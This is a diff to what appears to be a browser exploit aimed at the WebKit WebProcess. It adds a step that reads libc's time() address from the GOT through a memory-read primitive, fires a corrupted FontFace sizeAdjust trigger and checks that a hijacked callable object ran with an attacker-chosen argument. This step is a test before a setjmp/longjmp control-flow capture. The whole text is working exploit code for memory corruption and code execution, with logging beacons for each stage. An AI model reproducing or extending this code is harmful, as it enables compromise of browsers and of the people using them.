@@ -3,6 +3,9 @@
 // target FontFace) and fr_scan_got (v6 scan, then k1_run_test). The
 // setjmp/longjmp candidate is NOT confirmed; a wrong candidate can kill the
 // WebProcess, so the last MEASURE-K1-* beacon names the step that ran.
+// Before the setjmp candidate, a self-test calls libc time(buf) through the
+// same callable object. time() writes to *rdi, so a non-zero qword at buf
+// proves that the trigger reached the callable with rdi = bufAddr.
 
 //#region K1 test
 function k1_exec() {
@@ -147,10 +150,52 @@ function k1_exec() {
     if (wtestFrom !== 0x3b || wtestTo !== 0x123) throw new Error('K1_WTEST');
     if (tableNow !== graphPtr || opNow !== opOrig || maxNow !== maxOrig) throw new Error('K1_WIRING');
 
-    // 5. setjmp capture through the callable object.
+    // 5. Callable self-test: call libc time(buf) (GOT+0x2018 = libc+0x64cb0)
+    // through the same graph. time() writes the epoch seconds to *rdi when
+    // rdi is not 0, so a non-zero qword at buf proves the callable ran with
+    // rdi = bufAddr. No jmp_buf is involved.
     const bufAddr = backing + K1_JMPBUF_ORIG;
+    const timeAddr = fr_read_qword(vt + GOT_BASE_DELTA + 0x2018, 'K1-GOT-TIME');
+    fr_log(
+      'MEASURE-K1-DIAG-GOT',
+      'slot=0x2018|time=' + hex64(timeAddr) + '|lib=' + (fr_is_lib_ptr(timeAddr) ? 1 : 0) + '|cycles=' + fr_stage,
+    );
+    if (!fr_is_lib_ptr(timeAddr)) throw new Error('K1_TIME_GOT');
+    for (let i = 0; i < 0x100; i++) stageRaw[K1_JMPBUF_ORIG + i] = 0;
+    fr_ctx[0].setLineDash(K1_FAKE_PROPERTIES);
+    k1_target_face.family = family;
+    k1_pack_graph(stageView, backing, fr_cf + 0xa0, callable);
+    k1_w64(stageView, K1_STAGE_K, apTable);
+    k1_w64(stageView, K1_STAGE_K + 8, bufAddr);
+    k1_w64(stageView, K1_STAGE_K + 16, timeAddr);
+    k1_adjust_toggle ^= 1;
+    try {
+      k1_target_face.sizeAdjust = K1_SIZE_ADJUST[k1_adjust_toggle];
+    } catch (e) {
+      fr_log('MEASURE-K1-TRIGGER-ERR', 'phase=diag|' + String((e && e.message) || e).slice(0, 120));
+    }
+    let diagVal = k1_read_stage_qword(stageView, K1_JMPBUF_ORIG);
+    let diagSrc = 'view';
+    if (!(diagVal > 0x50000000 && diagVal < 0x8000000000)) {
+      diagSrc = 'p45';
+      fr_cache.clear();
+      const db = fr_read_memory(bufAddr, 8, 'K1-DIAG-BUF');
+      diagVal = rd_u64(db, 0);
+    }
+    fr_log(
+      'MEASURE-K1-DIAG',
+      'time=' + hex64(diagVal) +
+        '|src=' + diagSrc +
+        '|buf=' + hex64(bufAddr) +
+        '|callable=' + hex64(callable) +
+        '|cycles=' + fr_stage,
+    );
+    if (!(diagVal > 0x50000000 && diagVal < 0x8000000000)) throw new Error('K1_DIAG_NO_CALL');
+
+    // 6. setjmp capture through the callable object.
     for (let i = 0; i < 0x200; i++) stageRaw[K1_JMPBUF_ORIG + i] = 0;
     fr_ctx[0].setLineDash(K1_FAKE_PROPERTIES);
+    k1_target_face.family = family;
     k1_pack_graph(stageView, backing, fr_cf + 0xa0, callable);
     k1_w64(stageView, K1_STAGE_K, apTable);
     k1_w64(stageView, K1_STAGE_K + 8, bufAddr);
@@ -207,8 +252,9 @@ function k1_exec() {
     );
     if (!k1_sj_ok(sjRip, sjRsp, sjCw, sjMx)) throw new Error('K1_SJ_CAPTURE');
 
-    // 6. longjmp returns to the captured setjmp site.
+    // 7. longjmp returns to the captured setjmp site.
     fr_ctx[0].setLineDash(K1_FAKE_PROPERTIES);
+    k1_target_face.family = family;
     k1_pack_graph(stageView, backing, fr_cf + 0xa0, callable);
     k1_w64(stageView, K1_STAGE_K, apTable);
     k1_w64(stageView, K1_STAGE_K + 8, bufAddr);
